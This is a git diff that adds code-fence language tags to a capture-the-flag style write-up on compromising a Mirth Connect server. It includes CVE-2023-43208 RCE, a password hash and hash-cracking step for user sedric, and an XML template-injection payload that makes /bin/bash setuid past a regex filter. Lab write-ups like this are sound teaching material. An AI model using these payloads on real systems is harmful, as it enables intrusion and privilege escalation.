@@ -30,7 +30,7 @@ The scan found 3 ports:
 Browsing to the website hosted at port 80 greeted me with a NextGen Healthcare Mirth Connect dashboard. From this dashboard I was able to download a file called `webstart.jnlp` via the 'Launch Mirth Connect Administrator' button.
 ### 3. Foothold
 Reading the `webstart.jnlp` file revealed a version number at the very bottom of the file:
-```
+```xml
 <application-desc main-class="com.mirth.connect.client.ui.Mirth">
         <argument>https://10.129.244.184:443</argument>
         <argument>4.4.0</argument>
@@ -40,7 +40,7 @@ Reading the `webstart.jnlp` file revealed a version number at the very bottom of
 This version of Mirth Connect is vulnerable to RCE and labeled `CVE-2023-43208`. This vulnerability allows an unauthenticated attacker to send a malicious XML payload to the server, which gets processed without proper validation.
 
 I wrote the following script to craft and send the exploit to the target:
-```
+```python
 import sys
 import requests
 
@@ -157,7 +157,7 @@ sedric:u/+LBBOUnadiyFBsMOoIDPLbUR0rk59kEkPU17itdrVWA/kLMt3w+w==
 ```
 
 Since Mirth Connect uses a more secure hash, I had to write the following script to convert the hash into something hashcat could use:
-```
+```python
 #!/usr/bin/env python3
 import sys
 import base64
@@ -212,7 +212,7 @@ sedric@interpreter:/tmp$ ./pspy64
 
 After checking the permissions on that file, I found that the user `sedric` is allowed to read that file. After inspecting the file, I found that it was vulnerable to server side template injection via the `template()` function. The function passes weakly sanitized user input into an f-string which is then passed to an `eval()` statement:
 {% raw %}
-```
+```python
 def template(first, last, sender, ts, dob, gender):
     pattern = re.compile(r"^[a-zA-Z0-9._'\"(){}=+/]+$")
     
@@ -237,7 +237,7 @@ def template(first, last, sender, ts, dob, gender):
 {% endraw %}
 
 To exploit this, I crafted an xml payload with a command in place of the first name. To bypass the regex filtering, I simply used `chr(32)` instead of normal white spaces:
-```
+```xml
 <patient>
     <firstname>{__import__('os').system('chmod'+chr(32)+'+s'+chr(32)+'/bin/bash')}</firstname>
     <lastname>Hehehjhavsb</lastname>
